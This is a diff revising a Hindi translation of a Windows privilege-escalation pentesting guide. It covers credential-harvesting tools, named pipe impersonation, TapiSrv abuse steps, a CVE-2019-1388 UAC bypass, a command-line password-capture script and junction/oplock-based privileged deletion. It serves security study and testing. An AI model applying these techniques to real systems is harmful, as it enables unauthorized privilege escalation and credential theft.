+[**MSF-Credentials Plugin**](https://github.com/carlospolop/MSF-Credentials) **एक msf** प्लगइन है। मैंने यह प्लगइन बनाया है ताकि पीड़ित सिस्टम में क्रेडेंशियल खोजने वाले हर Metasploit POST मॉड्यूल को **अपने आप चलाया जा सके**।\
+[**Winpeas**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) इस पेज पर बताए गए पासवर्ड वाले सभी फ़ाइलों को अपने आप खोजता है।\
+[**Lazagne**](https://github.com/AlessandroZ/LaZagne) सिस्टम से पासवर्ड निकालने का एक और बेहतरीन टूल है।
 
-[**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) उन कई टूल्स के **sessions**, **usernames** और **पासवर्ड** खोजता है जो यह डेटा clear text में सहेजते हैं (PuTTY, WinSCP, FileZilla, SuperPuTTY और RDP)
+[**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) एक ऐसा टूल है जो कई टूल के **सेशन**, **यूज़रनेम** और **पासवर्ड** खोजता है, जो यह डेटा साधारण टेक्स्ट में सहेजते हैं (PuTTY, WinSCP, FileZilla, SuperPuTTY और RDP)।
 
 ```bash
 Import-Module path\to\SessionGopher.ps1;
@@ -2139,30 +2142,30 @@ Invoke-SessionGopher -AllDomain -o
 Invoke-SessionGopher -AllDomain -u domain.com\adm-arvanaghi -p s3cr3tP@ss
 ```
 
-## Leaked Handlers
+## <span class="translation-source-anchor" id="leaked-handlers"></span>लीक हुए हैंडलर
 
-कल्पना करें कि **SYSTEM के रूप में चल रही कोई process, full access के साथ एक नई process खोलती है** (`OpenProcess()`)। वही process **कम privileges के साथ एक नई process भी बनाती है** (`CreateProcess()`), लेकिन **main process के सभी खुले handles विरासत में देती है**।\
-फिर, यदि आपके पास **कम privileges वाली process का full access** है, तो आप `OpenProcess()` से बनाई गई **privileged process का खुला handle प्राप्त** कर सकते हैं और **shellcode inject कर सकते हैं**।\
-[इस vulnerability का पता लगाने और इसका exploit करने के तरीके के बारे में अधिक जानकारी के लिए यह उदाहरण पढ़ें।](leaked-handle-exploitation.md)\
-[अलग-अलग permission levels के साथ विरासत में मिले processes और threads के अधिक खुले handles (केवल full access वाले नहीं) को जांचने और उनका दुरुपयोग करने के तरीके की अधिक विस्तृत जानकारी के लिए यह **दूसरी पोस्ट पढ़ें**](http://dronesec.pw/blog/2019/08/22/exploiting-leaked-process-and-thread-handles/)।
+कल्पना करें कि **SYSTEM के रूप में चल रही कोई प्रक्रिया एक नई प्रक्रिया खोलती है** (`OpenProcess()`) और उसे **पूर्ण पहुँच** देती है। वही प्रक्रिया **एक नई प्रक्रिया भी बनाती है** (`CreateProcess()`), जिसे **कम विशेषाधिकार प्राप्त होते हैं, लेकिन वह मुख्य प्रक्रिया के सभी खुले हैंडल विरासत में लेती है**।\
+फिर, यदि आपके पास **कम विशेषाधिकार वाली प्रक्रिया तक पूर्ण पहुँच** है, तो आप `OpenProcess()` से बनाई गई **विशेषाधिकार प्राप्त प्रक्रिया के खुले हैंडल** को हासिल कर सकते हैं और **शेलकोड इंजेक्ट कर सकते हैं**।\
+[इस भेद्यता का **पता लगाने और उसका फायदा उठाने के तरीके** के बारे में अधिक जानकारी के लिए यह उदाहरण पढ़ें।](leaked-handle-exploitation.md)\
+[विभिन्न अनुमति स्तरों (सिर्फ़ पूर्ण पहुँच नहीं) के साथ विरासत में मिले प्रक्रियाओं और थ्रेड्स के अधिक खुले हैंडल की जाँच और दुरुपयोग करने के तरीके की अधिक संपूर्ण व्याख्या के लिए **यह अन्य पोस्ट पढ़ें**](http://dronesec.pw/blog/2019/08/22/exploiting-leaked-process-and-thread-handles/)।
 
-## Named Pipe Client Impersonation
+## <span class="translation-source-anchor" id="named-pipe-client-impersonation"></span>नेम्ड पाइप क्लाइंट प्रतिरूपण
 
-Shared memory segments, जिन्हें **pipes** कहा जाता है, processes के बीच communication और data transfer को सक्षम करते हैं।
+साझा मेमोरी सेगमेंट, जिन्हें **पाइप** कहा जाता है, प्रक्रियाओं के बीच संचार और डेटा स्थानांतरण को सक्षम करते हैं।
 
-Windows में **Named Pipes** नाम का एक feature है, जो असंबंधित processes को अलग-अलग networks पर भी data share करने देता है। यह client/server architecture जैसा है, जिसमें roles को **named pipe server** और **named pipe client** के रूप में परिभाषित किया जाता है।
+Windows में **नामित पाइप** नाम की एक सुविधा उपलब्ध है, जिससे असंबंधित प्रक्रियाएँ अलग-अलग नेटवर्क पर भी डेटा साझा कर सकती हैं। यह क्लाइंट/सर्वर संरचना जैसी होती है, जिसमें भूमिकाएँ **नामित पाइप सर्वर** और **नामित पाइप क्लाइंट** के रूप में परिभाषित होती हैं।
 
-जब कोई **client** pipe के ज़रिए data भेजता है, तो pipe सेट करने वाला **server**, **client की identity अपना सकता है**, बशर्ते उसके पास ज़रूरी **SeImpersonate** rights हों। ऐसे **privileged process** की पहचान करना, जो उस pipe के ज़रिए communicate करती है जिसकी आप नकल कर सकते हैं, **अधिक privileges पाने** का अवसर देता है: जब वह process आपके बनाए pipe के साथ interact करती है, तो आप उसकी identity अपना सकते हैं। ऐसा attack करने के निर्देश [**यहाँ**](named-pipe-client-impersonation.md) और [**यहाँ**](#from-high-integrity-to-system) मिल सकते हैं।
+जब कोई **क्लाइंट** पाइप के माध्यम से डेटा भेजता है, तो पाइप स्थापित करने वाला **सर्वर** **क्लाइंट** की **पहचान अपनाने** में सक्षम होता है, बशर्ते उसके पास आवश्यक **SeImpersonate** अधिकार हों। ऐसी **विशेषाधिकार प्राप्त प्रक्रिया** की पहचान करना, जो ऐसे पाइप के माध्यम से संचार करती हो जिसकी आप नकल कर सकते हैं, **अधिक विशेषाधिकार प्राप्त करने** का अवसर देता है—जब वह प्रक्रिया आपके स्थापित किए गए पाइप के साथ इंटरैक्ट करे, तब उसकी पहचान अपनाकर। ऐसा हमला करने के निर्देशों के लिए उपयोगी गाइड [**यहाँ**](named-pipe-client-impersonation.md) और [**यहाँ**](#from-high-integrity-to-system) मिल सकते हैं।
 
-इसके अलावा, निम्न tool, burp जैसे tool की मदद से **named pipe communication को intercept करने देता है:** [**https://github.com/gabriel-sztejnworcel/pipe-intercept**](https://github.com/gabriel-sztejnworcel/pipe-intercept) **और यह tool privescs खोजने के लिए सभी pipes को list और देखने देता है** [**https://github.com/cyberark/PipeViewer**](https://github.com/cyberark/PipeViewer)
+इसके अलावा, निम्नलिखित टूल आपको **Burp जैसे टूल से नेम्ड पाइप संचार को इंटरसेप्ट करने की सुविधा देता है:** [**https://github.com/gabriel-sztejnworcel/pipe-intercept**](https://github.com/gabriel-sztejnworcel/pipe-intercept) **और यह टूल प्रिविलेज एस्केलेशन के मौके खोजने के लिए सभी पाइप की सूची देखने और उन्हें जाँचने की सुविधा देता है** [**https://github.com/cyberark/PipeViewer**](https://github.com/cyberark/PipeViewer)
 
-## Telephony tapsrv remote DWORD write to RCE
+## <span class="translation-source-anchor" id="telephony-tapsrv-remote-dword-write-to-rce"></span>Telephony tapsrv के ज़रिए रिमोट DWORD लेखन से RCE
 
-Server mode में Telephony service (TapiSrv), `\\pipe\\tapsrv` (MS-TRP) को expose करती है। Remote authenticated client, mailslot-आधारित async event path का दुरुपयोग करके `ClientAttach` को किसी भी मौजूदा ऐसी file में मनमाना **4-byte write** करने के लिए इस्तेमाल कर सकता है, जिस पर `NETWORK SERVICE` लिख सकता है। इसके बाद Telephony admin rights हासिल करके service के रूप में arbitrary DLL load की जा सकती है। पूरा flow:
+सर्वर मोड में Telephony सेवा (TapiSrv) `\\pipe\\tapsrv` (MS-TRP) को एक्सपोज़ करती है। दूरस्थ रूप से प्रमाणित क्लाइंट, मेलस्लॉट-आधारित एसिंक्रोनस इवेंट पथ का दुरुपयोग करके `ClientAttach` को `NETWORK SERVICE` द्वारा लिखी जा सकने वाली किसी भी मौजूदा फ़ाइल में मनमाना **4-बाइट लेखन** करने के लिए इस्तेमाल कर सकता है, फिर Telephony एडमिन अधिकार प्राप्त करके सेवा के रूप में मनमानी DLL लोड कर सकता है। पूरा क्रम:
 
-- `pszDomainUser` को किसी writable मौजूदा path पर set करके `ClientAttach` करें → service उसे `CreateFileW(..., OPEN_EXISTING)` के ज़रिए खोलती है और async event writes के लिए इस्तेमाल करती है।
-- हर event, `Initialize` से attacker-controlled `InitContext` को उस handle में लिखता है। `LRegisterRequestRecipient` (`Req_Func 61`) से line app register करें, `TRequestMakeCall` (`Req_Func 121`) trigger करें, `GetAsyncEvents` (`Req_Func 0`) से fetch करें, फिर deterministic writes दोहराने के लिए unregister/shutdown करें।
-- `C:\Windows\TAPI\tsec.ini` में `[TapiAdministrators]` के तहत खुद को जोड़ें, reconnect करें, फिर arbitrary DLL path के साथ `GetUIDllName` call करके `NETWORK SERVICE` के रूप में `TSPI_providerUIIdentify` execute करें।
+- `ClientAttach` में `pszDomainUser` को लिखने योग्य मौजूदा पथ पर सेट करें → सेवा उसे `CreateFileW(..., OPEN_EXISTING)` के ज़रिए खोलती है और एसिंक्रोनस इवेंट लेखन के लिए उसका उपयोग करती है।
+- हर इवेंट, `Initialize` से हमलावर-नियंत्रित `InitContext` को उस हैंडल पर लिखता है। `LRegisterRequestRecipient` (`Req_Func 61`) से एक लाइन ऐप रजिस्टर करें, `TRequestMakeCall` (`Req_Func 121`) ट्रिगर करें, `GetAsyncEvents` (`Req_Func 0`) से प्राप्त करें, फिर दोबारा निश्चित रूप से लिखने के लिए रजिस्ट्रेशन रद्द करें/शटडाउन करें।
+- `C:\Windows\TAPI\tsec.ini` में `[TapiAdministrators]` के तहत अपना नाम जोड़ें, फिर से कनेक्ट करें, और मनमाना DLL पथ देकर `GetUIDllName` कॉल करें, ताकि `NETWORK SERVICE` के रूप में `TSPI_providerUIIdentify` निष्पादित हो।
 
 अधिक जानकारी:
 
@@ -2170,23 +2173,23 @@ Server mode में Telephony service (TapiSrv), `\\pipe\\tapsrv` (MS-TRP) क
 telephony-tapsrv-arbitrary-dword-write-to-rce.md
 {{#endref}}
 
-## विविध
+## <span class="translation-source-anchor" id="misc"></span>विविध
 
-### Windows में execute हो सकने वाली File Extensions
+### <span class="translation-source-anchor" id="file-extensions-that-could-execute-stuff-in-windows"></span>Windows में सामग्री निष्पादित कर सकने वाले फ़ाइल एक्सटेंशन
 
-**[https://filesec.io/](https://filesec.io/)** page देखें।
+यह पेज देखें **[https://filesec.io/](https://filesec.io/)**
 
-### Markdown renderers के ज़रिए Protocol handler / ShellExecute abuse
+### <span class="translation-source-anchor" id="protocol-handler--shellexecute-abuse-via-markdown-renderers"></span>Markdown रेंडरर के ज़रिए प्रोटोकॉल हैंडलर / ShellExecute का दुरुपयोग
 
-`ShellExecuteExW` को भेजे गए clickable Markdown links, खतरनाक URI handlers (`file:`, `ms-appinstaller:` या कोई भी registered scheme) trigger कर सकते हैं और current user के रूप में attacker-controlled files execute कर सकते हैं। देखें:
+`ShellExecuteExW` को भेजे गए क्लिक करने योग्य Markdown लिंक खतरनाक URI हैंडलर (`file:`, `ms-appinstaller:` या कोई भी पंजीकृत स्कीम) सक्रिय कर सकते हैं और हमलावर द्वारा नियंत्रित फ़ाइलों को वर्तमान उपयोगकर्ता के रूप में चला सकते हैं। देखें:
 
 {{#ref}}
 ../protocol-handler-shell-execute-abuse.md
 {{#endref}}
 
-### **Passwords के लिए Command Lines की Monitoring**
+### <span class="translation-source-anchor" id="monitoring-command-lines-for-passwords"></span>**पासवर्ड के लिए कमांड लाइन की निगरानी**
 
-जब आपको user के रूप में shell मिलता है, तो scheduled tasks या अन्य processes execute हो सकती हैं, जो **command line में credentials पास करती हैं**। नीचे दी गई script हर दो सेकंड में process command lines capture करती है और मौजूदा state की तुलना पिछली state से करके कोई भी अंतर output करती है।
+किसी उपयोगकर्ता के रूप में शेल मिलने पर, निर्धारित कार्य या अन्य प्रक्रियाएँ चल रही हो सकती हैं जो **कमांड लाइन पर क्रेडेंशियल भेजती हैं**। नीचे दी गई स्क्रिप्ट हर दो सेकंड में प्रक्रिया की कमांड लाइन कैप्चर करती है और वर्तमान स्थिति की तुलना पिछली स्थिति से करके कोई भी अंतर दिखाती है।
 
 ```bash
 while($true)
@@ -2198,15 +2201,15 @@ while($true)
 }
 ```
 
-## Processes से passwords चुराना
+## <span class="translation-source-anchor" id="stealing-passwords-from-processes"></span>प्रक्रियाओं से पासवर्ड चुराना
 
-## कम privilege वाले User से NT\AUTHORITY SYSTEM तक (CVE-2019-1388) / UAC Bypass
+## <span class="translation-source-anchor" id="from-low-priv-user-to-ntauthority-system-cve-2019-1388--uac-bypass"></span>कम विशेषाधिकार वाले उपयोगकर्ता से NT\AUTHORITY SYSTEM तक (CVE-2019-1388) / UAC बायपास
 
-यदि आपको graphical interface (console या RDP के ज़रिए) का access है और UAC enabled है, तो Microsoft Windows के कुछ versions में किसी unprivileged user से terminal या "NT\AUTHORITY SYSTEM" जैसे किसी अन्य process को चलाना संभव है।
+यदि आपको ग्राफ़िकल इंटरफ़ेस (कंसोल या RDP के माध्यम से) तक पहुँच है और UAC सक्षम है, तो Microsoft Windows के कुछ संस्करणों में किसी गैर-विशेषाधिकार प्राप्त उपयोगकर्ता से टर्मिनल या "NT\AUTHORITY SYSTEM" जैसी कोई अन्य प्रक्रिया चलाना संभव है।
 
-इससे एक ही vulnerability के ज़रिए privileges escalate करना और UAC bypass करना, दोनों संभव हो जाते हैं। इसके अलावा, कुछ भी install करने की ज़रूरत नहीं है और इस प्रक्रिया में इस्तेमाल किया गया binary Microsoft द्वारा signed और जारी किया गया है।
+इससे उसी भेद्यता का उपयोग करके एक ही समय में विशेषाधिकार बढ़ाना और UAC को बायपास करना संभव हो जाता है। इसके अतिरिक्त, कुछ भी इंस्टॉल करने की आवश्यकता नहीं होती और इस प्रक्रिया में उपयोग की गई बाइनरी Microsoft द्वारा जारी और हस्ताक्षरित है।
 
-कुछ प्रभावित systems ये हैं:
+प्रभावित सिस्टमों में से कुछ ये हैं:
 
 ```
 SERVER
@@ -2230,7 +2233,7 @@ Windows 10 1703	15063	link NOT opened
 Windows 10 1709	16299	link NOT opened
 ```
 
-इस vulnerability का exploit करने के लिए, निम्नलिखित चरण पूरे करना आवश्यक है:
+इस भेद्यता का फायदा उठाने के लिए, ये चरण पूरे करना आवश्यक है:
 
 ```
 1) Right click on the HHUPD.EXE file and run it as Administrator.
@@ -2250,44 +2253,44 @@ Windows 10 1709	16299	link NOT opened
 8) Remember to cancel setup and the UAC prompt to return to your desktop.
 ```
 
-आपके पास इस GitHub repository में सभी आवश्यक फ़ाइलें और जानकारी हैं:
+सभी आवश्यक फ़ाइलें और जानकारी निम्नलिखित GitHub रिपॉज़िटरी में उपलब्ध हैं:
 
 https://github.com/jas502n/CVE-2019-1388<sup>[[35]](#references)</sup>
 
-## Administrator Medium से High Integrity Level / UAC Bypass तक
+## <span class="translation-source-anchor" id="from-administrator-medium-to-high-integrity-level--uac-bypass"></span>Administrator के मध्यम से उच्च अखंडता स्तर तक / UAC बायपास
 
-**Integrity Levels** के बारे में जानने के लिए इसे पढ़ें:
+**अखंडता स्तरों के बारे में जानने के लिए** इसे पढ़ें:
 
 
 {{#ref}}
 integrity-levels.md
 {{#endref}}
 
-फिर **UAC और UAC bypasses** के बारे में जानने के लिए इसे पढ़ें:
+फिर **UAC और UAC बायपास के बारे में जानने के लिए इसे पढ़ें:**
 
 
 {{#ref}}
 ../authentication-credentials-uac-and-efs/uac-user-account-control.md
 {{#endref}}
 
-## Served Root में Upload Directory Junctions
+## <span class="translation-source-anchor" id="upload-directory-junctions-into-a-served-root"></span>सेवा-प्रदत्त रूट में डायरेक्टरी जंक्शन अपलोड करना
 
-कोई application एक अनुमानित upload subdirectory बना सकता है, उसमें caller द्वारा दिया गया filename लिख सकता है, और फिर फ़ाइल को process कर सकता है। यदि server-side write से पहले कोई low-privilege user उस subdirectory को हटा सके और उसकी जगह NTFS junction बना सके, तो write junction के ज़रिए web-served directory में जा सकता है। वहाँ रखी गई script web-service identity के रूप में चल सकती है, यदि server उस file type को execute करता हो। यह application-विशिष्ट arbitrary-write boundary है; केवल writable upload directory या पहले से मौजूद junction होने से यह साबित नहीं होता।
+कोई एप्लिकेशन अनुमान लगाने योग्य अपलोड सबडायरेक्टरी बना सकता है, उसमें कॉलर द्वारा दिया गया फ़ाइल नाम लिख सकता है और फिर फ़ाइल को प्रोसेस कर सकता है। यदि कम विशेषाधिकार वाला उपयोगकर्ता सर्वर-साइड लेखन से पहले उस सबडायरेक्टरी को हटाकर उसकी जगह NTFS जंक्शन रख सकता है, तो लेखन जंक्शन का अनुसरण करते हुए वेब-सेव्ड डायरेक्टरी में जा सकता है। यदि सर्वर उस फ़ाइल प्रकार को चलाता है, तो वहाँ रखी गई स्क्रिप्ट वेब-सेवा की पहचान के रूप में चल सकती है। यह एप्लिकेशन-विशिष्ट मनमाना-लेखन की सीमा है; केवल लिखने योग्य अपलोड डायरेक्टरी या मौजूदा जंक्शन होना इसका प्रमाण नहीं है।
 
-Upload handler में path construction और timing की पुष्टि करें, subdirectory पर user के प्रभावी delete/create अधिकार जाँचें, destination के प्रभावी ACLs देखें, पता करें कि writer reparse points को follow करता है या नहीं, और क्या web server उस destination में files execute करता है। Writer और web server की process identities की अलग-अलग पुष्टि करें। Passive inventory से directory ACLs और reparse metadata दिख सकते हैं, लेकिन उससे handler का behavior या भविष्य में junction swap होना साबित नहीं किया जा सकता। यदि execution service account के रूप में होता है, तो किसी अलग token-privilege path पर विचार करने से पहले **actual process token** की जाँच करें।
+अपलोड हैंडलर में सटीक पथ-निर्माण और समय-क्रम, सबडायरेक्टरी पर उपयोगकर्ता के प्रभावी हटाने/बनाने के अधिकार, गंतव्य की प्रभावी ACL, लेखक द्वारा रीपार्स पॉइंट का अनुसरण किए जाने की स्थिति, और उस गंतव्य में वेब सर्वर द्वारा फ़ाइलें चलाई जाती हैं या नहीं—इन सबकी जाँच करें। लेखक और वेब सर्वर की प्रक्रिया पहचानों की अलग-अलग पुष्टि करें। निष्क्रिय इन्वेंटरी से डायरेक्टरी ACL और रीपार्स मेटाडेटा दिख सकते हैं, लेकिन इससे हैंडलर का व्यवहार या भविष्य में जंक्शन बदलने की घटना प्रमाणित नहीं होती। यदि निष्पादन किसी सेवा खाते के रूप में होता है, तो किसी अलग टोकन-विशेषाधिकार मार्ग पर विचार करने से पहले **वास्तविक प्रक्रिया टोकन** की जाँच करें।
 
-## WNF-triggered privileged scheduled-task cleanup
+## <span class="translation-source-anchor" id="wnf-triggered-privileged-scheduled-task-cleanup"></span>WNF द्वारा ट्रिगर की गई विशेषाधिकार-युक्त निर्धारित कार्य की सफ़ाई
 
-ऐसा scheduled task जो manual execution को अस्वीकार करता है, फिर भी unprivileged trigger उजागर कर सकता है। किसी privileged task का audit करते समय उसका XML export करें और task DACL, principal और action के साथ-साथ **सभी** triggers की जाँच करें। विशेष रूप से, `WnfStateChangeTrigger` एक Windows Notification Facility (WNF) state का नाम बताता है; यदि उस securable state से current user को update publish करने की अनुमति मिलती है, तो `<AllowStartOnDemand>false</AllowStartOnDemand>` के बावजूद user task को उसके configured identity के तहत अप्रत्यक्ष रूप से शुरू कर सकता है।<sup>[[43]](#references)</sup>
+ऐसा निर्धारित कार्य जो मैन्युअल निष्पादन को अस्वीकार करता है, फिर भी कोई गैर-विशेषाधिकार प्राप्त ट्रिगर उजागर कर सकता है। विशेषाधिकार प्राप्त कार्य का ऑडिट करते समय, उसका XML निर्यात करें और उसके कार्य DACL, प्रिंसिपल तथा ऐक्शन के साथ-साथ **सभी** ट्रिगर्स की जाँच करें। विशेष रूप से, `WnfStateChangeTrigger` एक Windows Notification Facility (WNF) स्थिति का नाम बताता है; यदि उस सुरक्षित की जा सकने वाली स्थिति में वर्तमान उपयोगकर्ता को अपडेट प्रकाशित करने की अनुमति है, तो उपयोगकर्ता कॉन्फ़िगर की गई पहचान के तहत कार्य को अप्रत्यक्ष रूप से शुरू कर सकता है, भले ही `<AllowStartOnDemand>false</AllowStartOnDemand>`.<sup>[[43]](#references)</sup>
 
-उदाहरण के लिए, Recall का `\Microsoft\Windows\WindowsAI\Recall\PolicyConfiguration` task SYSTEM के रूप में चलता था, standard user से WNF state `7508BCA32C079E41` के updates स्वीकार करता था, और Recall disabled होने पर भी `%LOCALAPPDATA%\CoreAIPlatform.00\UKP\{GUID}` की जाँच करता था।<sup>[[43]](#references)</sup>
+उदाहरण के लिए, Recall `\Microsoft\Windows\WindowsAI\Recall\PolicyConfiguration` कार्य SYSTEM के रूप में चलता था, मानक उपयोगकर्ता से WNF स्थिति `7508BCA32C079E41` के अपडेट स्वीकार करता था, और फिर Recall अक्षम होने पर भी `%LOCALAPPDATA%\CoreAIPlatform.00\UKP\{GUID}` की जाँच करता था।<sup>[[43]](#references)</sup>
 
 ```powershell
 schtasks /query /tn "<TASK>" /xml > task.xml
 Select-String -Path .\task.xml -Pattern 'WnfStateChangeTrigger|StateName|UserId|ClassId|AllowStartOnDemand'
 ```
 
-पहुंचयोग्यता जाँचने के लिए, `ntdll.dll` से `ZwUpdateWnfStateData` resolve करें, आठ-बाइट state name के लिए एक empty update सबमिट करें, और return status का मिलान task के last-run data या Procmon activity से करें। नीचे दिया गया संक्षिप्त probe, Recall task के उदाहरण से लिया गया byte sequence इस्तेमाल करता है; जाँचे जा रहे task के लिए export किए गए bytes डालें।<sup>[[43]](#references)</sup>
+पहुंच की संभावना जाँचने के लिए, `ZwUpdateWnfStateData` को `ntdll.dll` से हल करें, आठ-बाइट स्थिति नाम के लिए खाली अपडेट भेजें, और लौटाए गए स्टेटस का कार्य के अंतिम-रन डेटा या Procmon गतिविधि से मिलान करें। निम्नलिखित सरलीकृत प्रोब Recall कार्य के उदाहरण में मौजूद बाइट अनुक्रम का उपयोग करता है; परीक्षणाधीन कार्य के लिए निर्यात किए गए बाइट इसके स्थान पर रखें।<sup>[[43]](#references)</sup>
 
 ```c
 #include <windows.h>
@@ -2302,33 +2305,33 @@ int main(void) {
 }
 ```
 
-### Recursive cleanup को privileged deletion में बदलना
+### <span class="translation-source-anchor" id="turning-recursive-cleanup-into-privileged-deletion"></span>पुनरावर्ती सफ़ाई को विशेषाधिकार-युक्त विलोपन में बदलना
 
-उपयोगी primitive केवल trigger नहीं, बल्कि attacker-controlled directory स्वीकार करने वाली privileged cleanup routine है। Enumeration से लेकर अंतिम बदलाव तक operation को trace करें: profile/session discovery, wildcard से चुने गए children, `SHCreateItemFromParsingName`, और `IFileOperation::DeleteItem` इस बात के मजबूत संकेत हैं कि पहले जाँचे गए pathname को बाद में recursively traverse किया जाएगा। यदि descendants को trusted directory handles के सापेक्ष open करके deletion से पहले validate नहीं किया जाता, तो attacker enumeration और उपयोग के बीच resolution बदल सकता है।<sup>[[43]](#references)</sup>
+उपयोगी प्रिमिटिव केवल ट्रिगर नहीं, बल्कि हमलावर-नियंत्रित डायरेक्टरी स्वीकार करने वाला विशेषाधिकार-युक्त सफ़ाई रूटीन है। गणना से लेकर अंतिम परिवर्तन तक की कार्रवाई का पता लगाएँ: प्रोफ़ाइल/सत्र की खोज, वाइल्डकार्ड से चुने गए चाइल्ड, `SHCreateItemFromParsingName`, और `IFileOperation::DeleteItem` इस बात के पुख्ता संकेत हैं कि पहले जाँचे गए पाथनेम को बाद में पुनरावर्ती रूप से ट्रैवर्स किया जाएगा। यदि वंशजों को विश्वसनीय डायरेक्टरी हैंडल के सापेक्ष नहीं खोला जाता और विलोपन से पहले उनकी पुष्टि नहीं की जाती, तो हमलावर गणना और उपयोग के बीच रिज़ॉल्यूशन बदल सकता है।<sup>[[43]](#references)</sup>
 
-नीचे बताए गए [oplock, junction और Object Manager symlink substitution](#from-folder-contents-delete-to-system-eop) के साथ WNF trigger का उपयोग करें: oplock cleaner को legitimate child चुनने के बाद रोकता है, जबकि writable ancestor को बदल दिया जाता है, ताकि दोबारा शुरू होने पर privileged delete `\RPC Control` के रास्ते protected target तक resolve हो। Recall chain में इससे SYSTEM द्वारा `C:\Config.Msi` को delete किया गया, जो documented MSI rollback technique के लिए आवश्यक था।<sup>[[31]](#references)[[43]](#references)</sup>
+WNF ट्रिगर को नीचे बताए गए [oplock, junction और Object Manager symlink substitution](#from-folder-contents-delete-to-system-eop) के साथ जोड़ें: oplock, वैध चाइल्ड चुन लेने के बाद क्लीनर को रोक देता है, जबकि लिखने योग्य पूर्वज को बदल दिया जाता है, ताकि फिर से शुरू हुआ विशेषाधिकार-युक्त विलोपन `\RPC Control` के रास्ते संरक्षित लक्ष्य तक पहुँचे। Recall शृंखला में इसके परिणामस्वरूप SYSTEM द्वारा `C:\Config.Msi` का विलोपन हुआ, जो दस्तावेज़ीकृत MSI rollback तकनीक के लिए आवश्यक था।<sup>[[31]](#references)[[43]](#references)</sup>
 
-### Nested descendants से shallow reparse-point fixes को bypass करना
+### <span class="translation-source-anchor" id="nested-descendants-bypass-shallow-reparse-point-fixes"></span>नेस्टेड वंशज सतही reparse-point सुधारों को निष्प्रभावी करते हैं
 
-केवल attacker-controlled root और उसके immediate child को validate करने से recursive pathname-based delete सुरक्षित नहीं होता। उन जाँचे गए objects को legitimate रहने दें और junction/oplock substitution को उनके नीचे एक अतिरिक्त child में रखें; `IFileOperation::DeleteItem` अंततः unvalidated descendant तक पहुँचकर उसके नए target को follow करेगा। CVE-2026-20941 इसी तरह के incomplete fix से बना था: पहले Recall patch ने `UKP` और GUID-जैसी directory को validate किया, लेकिन पुराना recursive deletion operation बनाए रखा।<sup>[[43]](#references)</sup>
+केवल हमलावर-नियंत्रित मूल डायरेक्टरी और उसके तुरंत नीचे के चाइल्ड की पुष्टि करने से पाथनेम-आधारित पुनरावर्ती विलोपन सुरक्षित नहीं होता। जाँची गई उन ऑब्जेक्ट्स को वैध ही रखें और junction/oplock substitution को उनके नीचे के किसी अतिरिक्त चाइल्ड में ले जाएँ; `IFileOperation::DeleteItem` अंततः उस अप्रमाणित वंशज तक पहुँचता है और उसके नए लक्ष्य का अनुसरण करता है। CVE-2026-20941 ठीक इसी तरह के अधूरे सुधार के कारण बना: Recall के पहले पैच ने `UKP` और GUID-जैसी डायरेक्टरी की पुष्टि की, लेकिन पुरानी पुनरावर्ती विलोपन कार्रवाई बरकरार रखी।<sup>[[43]](#references)</sup>
 
-सुरक्षित तरीका है कि **हर descendant** को पहले से trusted directory handle के सापेक्ष open करें, अंतिम resolved path/object प्राप्त करके verify करें, और deletion disposition उसी verified handle पर लागू करें। किसी prefix को validate करके फिर recursive path-based deletion पर निर्भर न हों। Patch review के दौरान वास्तविक call site पर structures भी जाँचें: इस मामले में `NtCreateFile` पर `OBJECT_ATTRIBUTES` के runtime inspection में non-null `RootDirectory` और relative `{GUID}\\secure_file.lock` name दिखा, जिससे misleading decompiler output गलत साबित हुआ, जिसमें दूसरे `FILE_DELETE_ON_CLOSE` primitive का संकेत था।<sup>[[43]](#references)</sup>
+सुरक्षित तरीका यह है कि **हर वंशज** को पहले से विश्वसनीय डायरेक्टरी हैंडल के सापेक्ष खोलें, अंतिम रिज़ॉल्व किए गए पाथ/ऑब्जेक्ट को प्राप्त करके सत्यापित करें, और विलोपन की स्थिति उसी सत्यापित हैंडल पर लागू करें। किसी प्रीफ़िक्स की पुष्टि करके फिर पाथ-आधारित पुनरावर्ती विलोपन पर वापस न जाएँ। पैच की समीक्षा के दौरान, वास्तविक कॉल साइट पर मौजूद संरचनाओं की भी जाँच करें: इस मामले में, `OBJECT_ATTRIBUTES` पर `NtCreateFile` की रनटाइम जाँच से गैर-शून्य `RootDirectory` और सापेक्ष `{GUID}\\secure_file.lock` नाम दिखा, जिससे भ्रामक डीकंपाइलर आउटपुट गलत साबित हुआ, जिसमें दूसरे `FILE_DELETE_ON_CLOSE` प्रिमिटिव का संकेत दिया गया था।<sup>[[43]](#references)</sup>
 
-## Arbitrary Folder Delete/Move/Rename से SYSTEM EoP तक
+## <span class="translation-source-anchor" id="from-arbitrary-folder-deletemoverename-to-system-eop"></span>मनमानी फ़ोल्डर हटाने/स्थानांतरित करने/नाम बदलने से SYSTEM EoP तक
 
-यह technique [**इस blog post में**](https://www.zerodayinitiative.com/blog/2022/3/16/abusing-arbitrary-file-deletes-to-escalate-privilege-and-other-great-tricks) बताई गई है और इसका exploit code [**यहाँ उपलब्ध है**](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs)।<sup>[[31]](#references)[[32]](#references)</sup>
+इस तकनीक का वर्णन [**इस ब्लॉग पोस्ट में**](https://www.zerodayinitiative.com/blog/2022/3/16/abusing-arbitrary-file-deletes-to-escalate-privilege-and-other-great-tricks) किया गया है, साथ ही एक्सप्लॉइट कोड [**यहाँ उपलब्ध है**](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs)।<sup>[[31]](#references)[[32]](#references)</sup>
 
-यह attack मूलतः Windows Installer के rollback feature का दुरुपयोग करके uninstallation के दौरान legitimate files को malicious files से बदलने पर आधारित है। इसके लिए attacker को एक **malicious MSI installer** बनाना होगा, जिसका उपयोग `C:\Config.Msi` folder को hijack करने के लिए किया जाएगा। बाद में Windows Installer इस folder में अन्य MSI packages की uninstallation के दौरान rollback files रखेगा; उन rollback files में malicious payload डालने के लिए बदलाव किया जा चुका होगा।
